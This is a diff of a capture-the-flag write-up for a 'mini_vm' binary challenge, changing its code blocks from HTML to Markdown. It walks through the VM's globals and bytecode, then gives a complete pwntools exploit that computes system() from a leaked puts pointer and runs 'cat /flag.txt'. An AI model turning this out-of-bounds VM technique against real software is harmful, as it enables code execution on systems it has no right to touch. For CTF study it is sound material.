@@ -26,18 +26,18 @@ checksec:
 
 The binary is a small non-PIE ELF. `main` prints a banner, then:
 
-<div class="code">
-<pre><code>4017e9  mov edx, 0x1000
+```asm
+4017e9  mov edx, 0x1000
 4017f5  lea rsi, 0x404324
 4017fd  call read(0, 0x404324, 0x1000)     ; program bytes
 401818  mov [0x405324], eax                ; program length
-4018a5  call run()</code></pre>
-</div>
+4018a5  call run()
+```
 
 Relevant globals:
 
-<div class="code">
-<pre><code>0x404080  VM stack base (qword array)
+```text
+0x404080  VM stack base (qword array)
 0x404320  sp
 0x404324  program buffer
 0x405324  program length
@@ -45,8 +45,8 @@ Relevant globals:
 0x404100  dlsym("puts")
 0x404108  dlsym("printf")
 0x404110  dlsym("exit")
-0x404118  0</code></pre>
-</div>
+0x404118  0
+```
 
 `init()` populates the three function pointers with `dlsym(RTLD_DEFAULT, name)`.
 
@@ -82,15 +82,15 @@ A pitfall found during development: `LOAD 0` is `stack[0]`, which is zero, not `
 
 Bytecode:
 
-<div class="code">
-<pre><code>LOAD 16                 ; puts@libc
+```text
+LOAD 16                 ; puts@libc
 PUSH64 (system - puts)  ; constant delta
 ADD                     ; system@libc
 STORE 40                ; stash it outside the push window
 PUSH64 0x404324+64      ; pointer to "cat /flag.txt" inside the program buffer
-CALL 24                 ; stack[24+16] = stack[40] -&gt; system(str)
-HALT</code></pre>
-</div>
+CALL 24                 ; stack[24+16] = stack[40] -> system(str)
+HALT
+```
 
 The command string sits at a known offset in the program buffer (non-PIE, `0x404324`), and the code halts before the PC reaches it.
 
@@ -98,65 +98,64 @@ Final detail: the service keeps the flag at `/flag.txt`, not in the working dire
 
 Run `python3 exploit.py <host> <port> REMOTE` (add `GDB` for a debugger session):
 
-<div class="code">
-  <div class="code-cap">exploit.py</div>
-<pre><code><span class="k">import</span> sys
-<span class="k">from</span> pwn <span class="k">import</span> *
-<!-- -->
-<span class="k">def</span> start(argv=[], *a, **kw):
-    <span class="k">if</span> args.GDB:
-        <span class="k">return</span> gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
-    <span class="k">elif</span> args.REMOTE:
-        <span class="k">return</span> remote(sys.argv[<span class="n">1</span>], int(sys.argv[<span class="n">2</span>]), *a, **kw)
-    <span class="k">else</span>:
-        <span class="k">return</span> process([exe] + argv, *a, **kw)
-<!-- -->
-gdbscript = <span class="s">'''
+```python title="exploit.py"
+import sys
+from pwn import *
+
+def start(argv=[], *a, **kw):
+    if args.GDB:
+        return gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
+    elif args.REMOTE:
+        return remote(sys.argv[1], int(sys.argv[2]), *a, **kw)
+    else:
+        return process([exe] + argv, *a, **kw)
+
+gdbscript = '''
 init-pwndbg
 set follow-fork-mode parent
 set follow-exec-mode same
 continue
-'''</span>.format(**locals())
-<!-- -->
-exe = <span class="s">'./x/handout/mini_vm'</span>
-elf = context.binary = ELF(exe, checksec=<span class="k">False</span>)
-libc = ELF(<span class="s">'./x/handout/libc.so.6'</span>, checksec=<span class="k">False</span>)
-context.terminal = [<span class="s">'tmux'</span>, <span class="s">'splitw'</span>, <span class="s">'-h'</span>]
-context.log_level = <span class="s">'info'</span>   <span class="c"># 'debug' for packet tracing</span>
-<!-- -->
-<span class="k">def</span> logleak(name, val):  log.success(name+<span class="s">' = %#x'</span> % val)
-<span class="k">def</span> loglibc(): log.success(<span class="s">'libc addr = %#x'</span> % libc.address)
-<span class="k">def</span> logpie(): log.success(<span class="s">'pie addr = %#x'</span> % elf.address)
-<span class="k">def</span> sa(delim,data): <span class="k">return</span> io.sendafter(delim,data)
-<span class="k">def</span> sla(delim,line): <span class="k">return</span> io.sendlineafter(delim,line)
-<span class="k">def</span> sl(line): <span class="k">return</span> io.sendline(line)
-<!-- -->
-<!-- -->
-<span class="c"># ===========================================================</span>
-<span class="c">#                    EXPLOIT GOES HERE</span>
-<span class="c"># ===========================================================</span>
-<!-- -->
-<span class="c"># opcodes: 1=PUSH64, 3=ADD, 6=STORE idx, 7=LOAD idx, 8=CALL idx, 12=HALT</span>
-<span class="c"># CALL idx -&gt; stack[idx+0x10]; slot 16 = dlsym("puts")</span>
-PROG = <span class="n">0x404324</span>          <span class="c"># bytecode buffer, non-PIE</span>
-STROFF = <span class="n">64</span>
+'''.format(**locals())
+
+exe = './x/handout/mini_vm'
+elf = context.binary = ELF(exe, checksec=False)
+libc = ELF('./x/handout/libc.so.6', checksec=False)
+context.terminal = ['tmux', 'splitw', '-h']
+context.log_level = 'info'   # 'debug' for packet tracing
+
+def logleak(name, val):  log.success(name+' = %#x' % val)
+def loglibc(): log.success('libc addr = %#x' % libc.address)
+def logpie(): log.success('pie addr = %#x' % elf.address)
+def sa(delim,data): return io.sendafter(delim,data)
+def sla(delim,line): return io.sendlineafter(delim,line)
+def sl(line): return io.sendline(line)
+
+
+# ===========================================================
+#                    EXPLOIT GOES HERE
+# ===========================================================
+
+# opcodes: 1=PUSH64, 3=ADD, 6=STORE idx, 7=LOAD idx, 8=CALL idx, 12=HALT
+# CALL idx -> stack[idx+0x10]; slot 16 = dlsym("puts")
+PROG = 0x404324          # bytecode buffer, non-PIE
+STROFF = 64
 STR_ADDR = PROG + STROFF
-DELTA = (libc.sym[<span class="s">'system'</span>] - libc.sym[<span class="s">'puts'</span>]) &amp; <span class="n">0xFFFFFFFFFFFFFFFF</span>
-CMD = b<span class="s">'cat /flag.txt'</span>
-<!-- -->
+DELTA = (libc.sym['system'] - libc.sym['puts']) & 0xFFFFFFFFFFFFFFFF
+CMD = b'cat /flag.txt'
+
 program = flat(
-    bytes([<span class="n">7</span>, <span class="n">16</span>]),              <span class="c"># LOAD 16  -&gt; puts@libc</span>
-    bytes([<span class="n">1</span>]), DELTA,           <span class="c"># PUSH64 delta</span>
-    bytes([<span class="n">3</span>]),                  <span class="c"># ADD      -&gt; system@libc</span>
-    bytes([<span class="n">6</span>, <span class="n">40</span>]),              <span class="c"># STORE 40</span>
-    bytes([<span class="n">1</span>]), STR_ADDR,        <span class="c"># PUSH64 str</span>
-    bytes([<span class="n">8</span>, <span class="n">24</span>]),              <span class="c"># CALL 24 (stack[40])</span>
-    bytes([<span class="n">12</span>]),                 <span class="c"># HALT</span>
+    bytes([7, 16]),              # LOAD 16  -> puts@libc
+    bytes([1]), DELTA,           # PUSH64 delta
+    bytes([3]),                  # ADD      -> system@libc
+    bytes([6, 40]),              # STORE 40
+    bytes([1]), STR_ADDR,        # PUSH64 str
+    bytes([8, 24]),              # CALL 24 (stack[40])
+    bytes([12]),                 # HALT
 )
-program = program.ljust(STROFF, b<span class="s">'\x00'</span>) + CMD + b<span class="s">'\x00'</span>
-<!-- -->
+program = program.ljust(STROFF, b'\x00') + CMD + b'\x00'
+
 io = start()
-sa(b<span class="s">'bytecode'</span>, program)
-<!-- -->
-io.interactive()</code></pre>
-</div>
+sa(b'bytecode', program)
+
+io.interactive()
+```
